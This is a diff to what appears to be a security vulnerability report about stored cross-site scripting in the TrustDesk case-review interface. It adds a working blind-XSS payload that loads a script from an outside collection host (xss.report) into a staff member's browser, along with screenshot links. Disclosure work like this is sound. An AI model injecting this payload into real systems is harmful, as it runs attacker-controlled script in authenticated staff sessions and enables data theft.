@@ -15,29 +15,39 @@ TrustDesk stores user-submitted report content and subsequently renders it withi
 5. Open the submitted case and verify whether the test marker executes in the staff browser.
 6. Record the execution evidence from your authorized test.
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
-<!-- Insert your independently verified test payload here. -->
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
+
+## POC (Proof of Concept)
 
 **Screenshot 1: Test Input Entered in the Report Submission Form**
 
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/0b7bfe7e-3a61-431d-a4e6-c1b6fa90d689" />
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/8a521079-8ca7-4b50-b965-21a16ee6563f" />
 
 **Screenshot 2: Successful Report Submission with Case Reference**
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/cb2d7427-0310-48c4-93af-68d874b0daea" />
 
 **Screenshot 3: TrustDesk Staff Authentication Screen**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/1f5ad63f-36be-4a17-98fd-f8c66df22f89" />
 
 **Screenshot 4: Stored Report Opened in the Administrative Case Viewer**
 
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/ab373d81-cb28-481e-b887-59e87a635f58" />
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/042bf97e-0ff0-42dc-b7ae-8bf1ed13f28b" />
 
 **Screenshot 5: Execution Evidence Associated with the Staff Review Page**
 
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/4a30772a-6394-410f-aec5-ddbad62f569a" />
 
 **Screenshot 6: Detailed Evidence of JavaScript Execution in the Review Context**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/fef71c88-b9d1-42f8-aefd-f34d19b06e5c" />
 
 ## Impact
 - Injected JavaScript may execute within an authenticated staff member's browser.
